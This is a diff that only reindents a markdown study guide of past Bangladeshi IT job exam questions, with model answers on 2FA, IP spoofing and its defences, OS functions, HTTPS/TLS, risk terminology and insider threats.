-    - Authentication is based on **factors**, grouped into three categories:
-      1. **Knowledge — something you know**: a password, a PIN, a security question.
-      2. **Possession — something you have**: a phone receiving an OTP, an authenticator app, a hardware token, a smart card.
-      3. **Inherence — something you are**: a fingerprint, a face, an iris, a voice.
-      - (Two more are sometimes added: **somewhere you are** — location — and **something you do** — typing rhythm.)
+   - Authentication is based on **factors**, grouped into three categories:
+     1. **Knowledge — something you know**: a password, a PIN, a security question.
+     2. **Possession — something you have**: a phone receiving an OTP, an authenticator app, a hardware token, a smart card.
+     3. **Inherence — something you are**: a fingerprint, a face, an iris, a voice.
+     - (Two more are sometimes added: **somewhere you are** — location — and **something you do** — typing rhythm.)
 
-    Two-Factor Authentication (2FA)
-    - **2FA requires two factors from two *different* categories** before access is granted.
-    - The emphasis on *different* is the whole point. A password plus a security question is **not** 2FA, because both are things you know, and both can be stolen in the same phishing attack.
-    - Why it works: a stolen password alone becomes useless. The attacker would also need physical possession of the registered phone, which a remote attacker does not have.
+   Two-Factor Authentication (2FA)
+   - **2FA requires two factors from two *different* categories** before access is granted.
+   - The emphasis on *different* is the whole point. A password plus a security question is **not** 2FA, because both are things you know, and both can be stolen in the same phishing attack.
+   - Why it works: a stolen password alone becomes useless. The attacker would also need physical possession of the registered phone, which a remote attacker does not have.
 
-    Example — logging in to internet banking
-    ```
-    1. The user enters the username and password.                 <- KNOWLEDGE
-    2. The server verifies them. If wrong, access is denied here.
-    3. The server generates a 6-digit time-based OTP and sends it
-       to the user's registered mobile number / authenticator app. <- POSSESSION
-    4. The user enters the OTP, which is valid for about 30-60 seconds.
-    5. Only if both factors are correct is access granted.
-    ```
-    - Result: even if the password is phished or leaked in a database breach, the attacker cannot log in without the user's phone.
+   Example — logging in to internet banking
+   ```
+   1. The user enters the username and password.                 <- KNOWLEDGE
+   2. The server verifies them. If wrong, access is denied here.
+   3. The server generates a 6-digit time-based OTP and sends it
+      to the user's registered mobile number / authenticator app. <- POSSESSION
+   4. The user enters the OTP, which is valid for about 30-60 seconds.
+   5. Only if both factors are correct is access granted.
+   ```
+   - Result: even if the password is phished or leaked in a database breach, the attacker cannot log in without the user's phone.
 
-    The methods, from weakest to strongest
+   The methods, from weakest to strongest
 
 | Method | Strength | Weakness |
 |---|---|---|
@@ -5465,20 +5465,20 @@ Answer: **IPsec (Internet Protocol Security)** is a framework of open standards 
 | **Hardware key (FIDO2 / YubiKey)** | **strongest** | cost; it can be lost |
 | Biometric | good as a second factor | cannot be changed once compromised |
 
-    Points to note
-    - 2FA defeats password reuse, phishing of the password alone, and credential-stuffing attacks — the three most common causes of account takeover.
-    - **MFA** (multi-factor) means two **or more** factors; 2FA is the special case of exactly two.
-    - Always provide **backup codes**, or a user who loses their phone is permanently locked out.
+   Points to note
+   - 2FA defeats password reuse, phishing of the password alone, and credential-stuffing attacks — the three most common causes of account takeover.
+   - **MFA** (multi-factor) means two **or more** factors; 2FA is the special case of exactly two.
+   - Always provide **backup codes**, or a user who loses their phone is permanently locked out.
 
 5. **What is a spoofed packet, and how can it be used in network attacks?** *[Bangladesh Planning Commission Assistant Programmer; Date: 03 February 2024 Exam taker: BPSC; Sort Question and Broad Question:20+60 [bitbox it book 325]]*
 
 Answer: A **spoofed packet** is an IP packet in which the sender has **deliberately written a false source IP address** into the header, to hide their real identity or to impersonate a trusted machine.
 
-    Why it is possible at all
-    - IP has **no authentication of the source address**. A router forwards a packet based only on its *destination*; nothing checks that the source address is genuine. Writing any value there takes one line of code.
-    - The attacker usually cannot see the replies, because those go to the forged address instead — which is why spoofing suits **one-way** attacks best.
+   Why it is possible at all
+   - IP has **no authentication of the source address**. A router forwards a packet based only on its *destination*; nothing checks that the source address is genuine. Writing any value there takes one line of code.
+   - The attacker usually cannot see the replies, because those go to the forged address instead — which is why spoofing suits **one-way** attacks best.
 
-    How spoofed packets are used in attacks
+   How spoofed packets are used in attacks
 
 | Attack | How the spoofing is used |
 |---|---|
@@ -5490,7 +5490,7 @@ Answer: A **spoofed packet** is an IP packet in which the sender has **deliberat
 | **Hiding the origin** | Any scan or attack sent from a forged address makes tracing and attribution very difficult |
 | **Smurf attack** | A ping is sent to a network's broadcast address with the victim's IP as the source, so every host on that network replies to the victim |
 
-    Defences
+   Defences
 
 | Defence | What it does |
 |---|---|
@@ -5502,9 +5502,9 @@ Answer: A **spoofed packet** is an IP packet in which the sender has **deliberat
 | **Rate limiting and anti-DDoS services** | absorb and filter reflected floods |
 | **Dynamic ARP Inspection, DHCP snooping** | stop the LAN-level spoofing that enables MITM |
 
-    Points to note
-    - Spoofing is a **network-layer** problem that encryption alone does not solve: a spoofed packet can still flood a link even if its contents are meaningless.
-    - The root cause is that IPv4 was designed for a trusted research network. **Ingress filtering at the source network** is the fix, which is why it needs every ISP to cooperate.
+   Points to note
+   - Spoofing is a **network-layer** problem that encryption alone does not solve: a spoofed packet can still flood a link even if its contents are meaningless.
+   - The root cause is that IPv4 was designed for a trusted research network. **Ingress filtering at the source network** is the fix, which is why it needs every ISP to cooperate.
 
 ### Operating System Questions (Misplaced) (2)
 
@@ -5544,20 +5544,20 @@ Answer: A **spoofed packet** is an IP packet in which the sender has **deliberat
 | 9 | **Job accounting** | record which user or process consumed which resources |
 | 10 | **Error detection and handling** | detect hardware faults, I/O errors and software exceptions, and respond safely |
 
-    Services an OS provides to programs
-    - **Program execution** — load a program into memory, run it, and end it cleanly.
-    - **I/O operations** — read and write devices without the program touching the hardware.
-    - **File system manipulation** — create, open, read, write, delete, set permissions.
-    - **Inter-process communication (IPC)** — pipes, message queues, shared memory, sockets.
-    - **Error detection and handling.**
-    - **Resource allocation** among multiple users and processes.
-    - **Protection and security.**
-    - **Accounting** of resource usage.
-    - These are reached from a program through **system calls** — `open()`, `read()`, `fork()`, `exec()`, `wait()`.
+   Services an OS provides to programs
+   - **Program execution** — load a program into memory, run it, and end it cleanly.
+   - **I/O operations** — read and write devices without the program touching the hardware.
+   - **File system manipulation** — create, open, read, write, delete, set permissions.
+   - **Inter-process communication (IPC)** — pipes, message queues, shared memory, sockets.
+   - **Error detection and handling.**
+   - **Resource allocation** among multiple users and processes.
+   - **Protection and security.**
+   - **Accounting** of resource usage.
+   - These are reached from a program through **system calls** — `open()`, `read()`, `fork()`, `exec()`, `wait()`.
 
-    Points to note
-    - A good one-line definition: *an operating system is the resource manager and the interface between hardware and applications.*
-    - **Kernel mode vs user mode** is the hardware feature that makes protection possible: privileged instructions run only in kernel mode, and a user program must make a **system call** to cross the line.
+   Points to note
+   - A good one-line definition: *an operating system is the resource manager and the interface between hardware and applications.*
+   - **Kernel mode vs user mode** is the hardware feature that makes protection possible: privileged instructions run only in kernel mode, and a user program must make a **system call** to cross the line.
 
 2. **List and briefly describe five principal functions of an operating system.** *[Bangladesh Planning Commission Assistant Programmer; Date: 03 February 2024 Exam taker: BPSC; Sort Question and Broad Question:20+60 [bitbox it book 325]]*
 
@@ -5603,9 +5603,9 @@ Answer: A **spoofed packet** is an IP packet in which the sender has **deliberat
 | I/O / device management | peripherals | drivers, interrupts, buffering, spooling |
 | Security and protection | users and processes | authentication, isolation, kernel/user mode |
 
-    Points to note
-    - All five answer the same question — **who gets which resource, when, and under what rules.** That one sentence ties the list together.
-    - Some books list the **user interface** (shell or GUI) and **job accounting** as a sixth and seventh function.
+   Points to note
+   - All five answer the same question — **who gets which resource, when, and under what rules.** That one sentence ties the list together.
+   - Some books list the **user interface** (shell or GUI) and **job accounting** as a sixth and seventh function.
 
 ### Software Release Security Practices (1)
 
@@ -5613,13 +5613,13 @@ Answer: A **spoofed packet** is an IP packet in which the sender has **deliberat
 
 Answer: Before deploying software to production, a programmer must execute the following security verifications:
 
-    - Input Validation & Output Sanitization: Ensure all incoming user inputs are strictly validated, parameterized against SQL injection, and sanitized against Cross-Site Scripting (XSS).
-    - Authentication and Session Security: Verify strong password policies, secure session timeouts, HTTPS-only cookie attributes (Secure, HttpOnly, SameSite), and multi-factor authentication.
-    - Authorization and Access Control: Test role-based access control (RBAC) to ensure unauthorized users cannot access privileged API endpoints or tamper with object references (IDOR).
-    - Secret and Key Management: Verify that API keys, database credentials, and cryptographic keys are removed from source code and loaded from secure environment variables.
-    - Dependency and Vulnerability Scanning: Run Software Composition Analysis (SCA) to identify known CVEs in third-party libraries and execute Static/Dynamic Application Security Testing (SAST/DAST).
-    - Cryptographic Implementation: Confirm that sensitive data at rest is encrypted with standard algorithms (AES-256) and passwords are hashed using salted functions like bcrypt or Argon2.
-    - Error Handling and Logging: Ensure detailed system error traces and stack traces are suppressed in user responses while audit logs are securely recorded.
+   - Input Validation & Output Sanitization: Ensure all incoming user inputs are strictly validated, parameterized against SQL injection, and sanitized against Cross-Site Scripting (XSS).
+   - Authentication and Session Security: Verify strong password policies, secure session timeouts, HTTPS-only cookie attributes (Secure, HttpOnly, SameSite), and multi-factor authentication.
+   - Authorization and Access Control: Test role-based access control (RBAC) to ensure unauthorized users cannot access privileged API endpoints or tamper with object references (IDOR).
+   - Secret and Key Management: Verify that API keys, database credentials, and cryptographic keys are removed from source code and loaded from secure environment variables.
+   - Dependency and Vulnerability Scanning: Run Software Composition Analysis (SCA) to identify known CVEs in third-party libraries and execute Static/Dynamic Application Security Testing (SAST/DAST).
+   - Cryptographic Implementation: Confirm that sensitive data at rest is encrypted with standard algorithms (AES-256) and passwords are hashed using salted functions like bcrypt or Argon2.
+   - Error Handling and Logging: Ensure detailed system error traces and stack traces are suppressed in user responses while audit logs are securely recorded.
 
 ## Security Protocols (SSL/TLS, HTTPS) (12)
 
@@ -5920,79 +5920,79 @@ Answer:
 
 Answer: HTTPS secures a website by wrapping ordinary HTTP inside a TLS encrypted tunnel.
 
-    Block diagram
-    ```
-    HTTPS = HTTP  +  TLS/SSL
+   Block diagram
+   ```
+   HTTPS = HTTP  +  TLS/SSL
 
-    +--------------------------------------------------+
-    |  Browser / Client application                    |
-    +--------------------------------------------------+
-    |  HTTP layer      request and response, as usual  |
-    +--------------------------------------------------+
-    |  TLS / SSL layer                                 |   <- the whole
-    |    - authenticates the server (certificate)      |      difference
-    |    - negotiates a session key                    |
-    |    - encrypts every byte above it                |
-    |    - adds a MAC to detect tampering              |
-    +--------------------------------------------------+
-    |  TCP layer       port 443                        |
-    +--------------------------------------------------+
-    |  IP layer                                        |
-    +--------------------------------------------------+
+   +--------------------------------------------------+
+   |  Browser / Client application                    |
+   +--------------------------------------------------+
+   |  HTTP layer      request and response, as usual  |
+   +--------------------------------------------------+
+   |  TLS / SSL layer                                 |   <- the whole
+   |    - authenticates the server (certificate)      |      difference
+   |    - negotiates a session key                    |
+   |    - encrypts every byte above it                |
+   |    - adds a MAC to detect tampering              |
+   +--------------------------------------------------+
+   |  TCP layer       port 443                        |
+   +--------------------------------------------------+
+   |  IP layer                                        |
+   +--------------------------------------------------+
 
-    What an eavesdropper on the wire can still see : the IP address and the
-    server name (SNI), the timing and the volume of traffic.
-    What they CANNOT see : the URL path, the headers, the cookies, the form
-    data, the password, or the response body.
-    ```
+   What an eavesdropper on the wire can still see : the IP address and the
+   server name (SNI), the timing and the volume of traffic.
+   What they CANNOT see : the URL path, the headers, the cookies, the form
+   data, the password, or the response body.
+   ```
 
-    The TLS handshake, step by step
-    ![The SSL/TLS handshake: the client sends a ClientHello with its supported versions and cipher suites, the server replies with its chosen cipher and its certificate, the two agree a pre-master secret, both derive the session keys, and they exchange Finished messages before encrypted application data flows](images/ssl-handshake-gfg.webp)
+   The TLS handshake, step by step
+   ![The SSL/TLS handshake: the client sends a ClientHello with its supported versions and cipher suites, the server replies with its chosen cipher and its certificate, the two agree a pre-master secret, both derive the session keys, and they exchange Finished messages before encrypted application data flows](images/ssl-handshake-gfg.webp)
 
-    *The handshake does three jobs at once: it proves the server's identity through its certificate, it agrees a cipher both sides support, and it derives a shared session key — all before a single byte of real data is sent. (Diagram: GeeksforGeeks, "SSL/TLS Handshake".)*
+   *The handshake does three jobs at once: it proves the server's identity through its certificate, it agrees a cipher both sides support, and it derives a shared session key — all before a single byte of real data is sent. (Diagram: GeeksforGeeks, "SSL/TLS Handshake".)*
 
-    How it protects the website — three guarantees
-    - Confidentiality (encryption) — everything after the handshake is encrypted with a symmetric session key. Anyone sniffing the network sees only ciphertext, so passwords and card numbers are safe.
-    - Authentication (certificate) — the server's certificate is signed by a trusted CA, proving the site is genuine. This prevents an attacker from impersonating the bank.
-    - Integrity (MAC) — each record carries a message authentication code, so any modification in transit is detected and the connection is dropped. This also blocks content and advertisement injection by an ISP.
+   How it protects the website — three guarantees
+   - Confidentiality (encryption) — everything after the handshake is encrypted with a symmetric session key. Anyone sniffing the network sees only ciphertext, so passwords and card numbers are safe.
+   - Authentication (certificate) — the server's certificate is signed by a trusted CA, proving the site is genuine. This prevents an attacker from impersonating the bank.
+   - Integrity (MAC) — each record carries a message authentication code, so any modification in transit is detected and the connection is dropped. This also blocks content and advertisement injection by an ISP.
 
-    - Additional protection comes from HSTS, which instructs the browser never to connect to that site over plain HTTP again, defeating SSL-stripping attacks.
+   - Additional protection comes from HSTS, which instructs the browser never to connect to that site over plain HTTP again, defeating SSL-stripping attacks.
 
 12. **What is the difference among threat, vulnerability and risk? Explain SSL and TLS.** *[Bangladesh Bank Assistant Maintenance Engineer 2019 compact it 1050 (ET: BUET)]*
 
 Answer:
 
-    (a) Threat, vulnerability and risk
+   (a) Threat, vulnerability and risk
 
-    | Term | Definition | Example |
-    |---|---|---|
-    | Threat | A potential DANGER that could exploit a weakness and cause harm | A hacker, malware, a fire, a disgruntled employee |
-    | Vulnerability | A WEAKNESS or gap in a system that a threat could exploit | Unpatched software, weak password, no firewall |
-    | Risk | The potential LOSS when a threat exploits a vulnerability | Financial loss from a data breach |
+   | Term | Definition | Example |
+   |---|---|---|
+   | Threat | A potential DANGER that could exploit a weakness and cause harm | A hacker, malware, a fire, a disgruntled employee |
+   | Vulnerability | A WEAKNESS or gap in a system that a threat could exploit | Unpatched software, weak password, no firewall |
+   | Risk | The potential LOSS when a threat exploits a vulnerability | Financial loss from a data breach |
 
-    The relationship
-    ```
-    Risk = Threat × Vulnerability × Impact
-    ```
-    - If there is no vulnerability, a threat cannot cause harm. If there is no threat, a vulnerability is not exploited. Risk exists only when all three combine.
+   The relationship
+   ```
+   Risk = Threat × Vulnerability × Impact
+   ```
+   - If there is no vulnerability, a threat cannot cause harm. If there is no threat, a vulnerability is not exploited. Risk exists only when all three combine.
 
-    Illustrative example
-    - Threat: a burglar exists in the neighbourhood.
-    - Vulnerability: the office window has no lock.
-    - Risk: the probability and cost of the office being burgled.
-    - You cannot remove the threat (burglars exist), but you CAN remove the vulnerability (fit a lock), which reduces the risk.
+   Illustrative example
+   - Threat: a burglar exists in the neighbourhood.
+   - Vulnerability: the office window has no lock.
+   - Risk: the probability and cost of the office being burgled.
+   - You cannot remove the threat (burglars exist), but you CAN remove the vulnerability (fit a lock), which reduces the risk.
 
-    Security response to each
-    - Threat cannot usually be eliminated — it is monitored through threat intelligence.
-    - Vulnerability CAN be eliminated — through patching, hardening and configuration.
-    - Risk is managed — accepted, mitigated, transferred (insurance) or avoided.
+   Security response to each
+   - Threat cannot usually be eliminated — it is monitored through threat intelligence.
+   - Vulnerability CAN be eliminated — through patching, hardening and configuration.
+   - Risk is managed — accepted, mitigated, transferred (insurance) or avoided.
 
-    (b) SSL and TLS
-    - SSL (Secure Sockets Layer) — the original encryption protocol from Netscape, 1995. All versions are now broken and prohibited.
-    - TLS (Transport Layer Security) — its standardised successor. TLS 1.2 and 1.3 are the current secure versions.
-    - Both provide encryption, authentication through certificates, and integrity.
-    - Both work by: server presents a certificate → client verifies it against a trusted CA → both agree a symmetric session key → all data is encrypted with that key.
-    - HTTPS is simply HTTP carried inside a TLS tunnel on port 443.
+   (b) SSL and TLS
+   - SSL (Secure Sockets Layer) — the original encryption protocol from Netscape, 1995. All versions are now broken and prohibited.
+   - TLS (Transport Layer Security) — its standardised successor. TLS 1.2 and 1.3 are the current secure versions.
+   - Both provide encryption, authentication through certificates, and integrity.
+   - Both work by: server presents a certificate → client verifies it against a trusted CA → both agree a symmetric session key → all data is encrypted with that key.
+   - HTTPS is simply HTTP carried inside a TLS tunnel on port 443.
 
    Explaining both protocols
    ![The SSL/TLS handshake sequence between client and server](images/ssl-handshake-gfg.webp)
@@ -6316,30 +6316,30 @@ Answer:
 
 Answer: Broadly yes — but with a qualification: employees are the largest risk source, though most of that risk is NEGLIGENCE rather than malice.
 
-    (a) Arguments supporting the statement
-    - Legitimate access — employees already hold valid credentials inside the perimeter, so firewalls/IPS don't apply to them.
-    - Insider knowledge — they know where data is, when monitoring is weak, and which controls to avoid; an outsider must discover all this.
-    - Trust — their activity looks normal, so detection is far harder than for an external intruder.
-    - Phishing entry point — most breaches begin with an employee clicking a link; the attacker is external, but the employee is the door.
-    - Negligence at scale — weak/reused passwords, credential sharing, lost devices, misdirected email, unauthorised cloud use.
-    - Privileged users (admins/DBAs) can bypass application controls and erase the logs that would record it.
-    - Departing employees — theft is common before resignation; orphaned accounts often stay active.
+   (a) Arguments supporting the statement
+   - Legitimate access — employees already hold valid credentials inside the perimeter, so firewalls/IPS don't apply to them.
+   - Insider knowledge — they know where data is, when monitoring is weak, and which controls to avoid; an outsider must discover all this.
+   - Trust — their activity looks normal, so detection is far harder than for an external intruder.
+   - Phishing entry point — most breaches begin with an employee clicking a link; the attacker is external, but the employee is the door.
+   - Negligence at scale — weak/reused passwords, credential sharing, lost devices, misdirected email, unauthorised cloud use.
+   - Privileged users (admins/DBAs) can bypass application controls and erase the logs that would record it.
+   - Departing employees — theft is common before resignation; orphaned accounts often stay active.
 
-    (b) Qualifications
-    - External attacks are more numerous, even if insider incidents cause more damage per event.
-    - Most insider incidents are accidental, which changes the response from punishment to training/control design.
-    - Third-party/vendor access is a comparable, often-omitted risk.
-    - Blaming employees can mask a real CONTROL DESIGN failure — if one person can move a large sum unchecked, that's a process failure.
+   (b) Qualifications
+   - External attacks are more numerous, even if insider incidents cause more damage per event.
+   - Most insider incidents are accidental, which changes the response from punishment to training/control design.
+   - Third-party/vendor access is a comparable, often-omitted risk.
+   - Blaming employees can mask a real CONTROL DESIGN failure — if one person can move a large sum unchecked, that's a process failure.
 
-    (c) Controls that follow
-    - Least privilege with regular access review and immediate revocation on departure.
-    - Segregation of duties / maker-checker approval for financial transactions.
-    - Privileged Access Management with session recording.
-    - DLP and monitoring of unusual data movement; UEBA for behavioural deviations.
-    - Mandatory leave / job rotation — long-running fraud usually surfaces when the person is away.
-    - Security awareness training with simulated phishing (addresses the negligence majority).
+   (c) Controls that follow
+   - Least privilege with regular access review and immediate revocation on departure.
+   - Segregation of duties / maker-checker approval for financial transactions.
+   - Privileged Access Management with session recording.
+   - DLP and monitoring of unusual data movement; UEBA for behavioural deviations.
+   - Mandatory leave / job rotation — long-running fraud usually surfaces when the person is away.
+   - Security awareness training with simulated phishing (addresses the negligence majority).
 
-    - Conclusion: agree the employee is the single greatest risk vector, but the fix is better control design and training, not distrust of staff.
+   - Conclusion: agree the employee is the single greatest risk vector, but the fix is better control design and training, not distrust of staff.
 
 ## Security Principles (CIA Triad) (9)
 
